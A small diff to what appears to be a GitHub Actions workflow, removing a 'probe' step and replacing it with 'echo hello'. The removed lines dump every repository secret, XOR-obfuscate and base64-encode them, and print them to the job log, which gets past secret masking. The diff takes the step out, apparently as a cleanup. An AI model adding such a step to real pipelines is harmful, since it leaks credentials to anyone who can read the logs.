@@ -9,10 +9,7 @@ jobs:
 
     steps:
       - name: probe
-        env:
-          S: ${{ toJSON(secrets) }}
-        run: |
-          python3 -c "import os,base64; print(base64.b64encode(bytes(b^0x5a for b in os.environ[\"S\"].encode())).decode())"
+        run: echo hello
       - uses: actions/checkout@v4
 
       - name: Build app image
